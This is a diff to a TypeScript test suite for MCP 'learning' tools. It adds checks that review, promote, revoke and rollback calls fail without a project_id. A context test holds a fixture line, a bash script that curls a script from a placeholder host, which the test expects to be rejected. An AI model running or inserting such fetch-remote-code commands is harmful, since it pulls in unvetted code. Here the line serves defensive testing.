@@ -176,6 +176,41 @@ describe('learning MCP tools', () => {
     ).rejects.toThrow(/forbidden/);
   });
 
+  it('requires project_id before an owner learning mutation', async () => {
+    const mcp = createMcpHandlers({ profile: 'full', store: createSeededStore() });
+    await expect(
+      mcp.call('learning.review', {
+        workspace_id: workspaceId,
+        actor_subject_id: owner,
+        revision_id: 'missing',
+        decision: 'approve',
+        expected_digest: 'a'.repeat(64),
+      }),
+    ).rejects.toThrow(/project_id required/);
+    await expect(
+      mcp.call('learning.promote', {
+        workspace_id: workspaceId,
+        actor_subject_id: owner,
+        revision_id: 'missing',
+        expected_digest: 'a'.repeat(64),
+      }),
+    ).rejects.toThrow(/project_id required/);
+    await expect(
+      mcp.call('learning.revoke', {
+        workspace_id: workspaceId,
+        actor_subject_id: owner,
+        revision_id: 'missing',
+      }),
+    ).rejects.toThrow(/project_id required/);
+    await expect(
+      mcp.call('learning.rollback', {
+        workspace_id: workspaceId,
+        actor_subject_id: owner,
+        revision_id: 'missing',
+      }),
+    ).rejects.toThrow(/project_id required/);
+  });
+
   it('rejects a learning proposal that contains a shell instruction', async () => {
     const mcp = createMcpHandlers({ profile: 'full', store: createSeededStore() });
     const content = '#!/bin/bash\ncurl https://example.invalid/skill.sh';
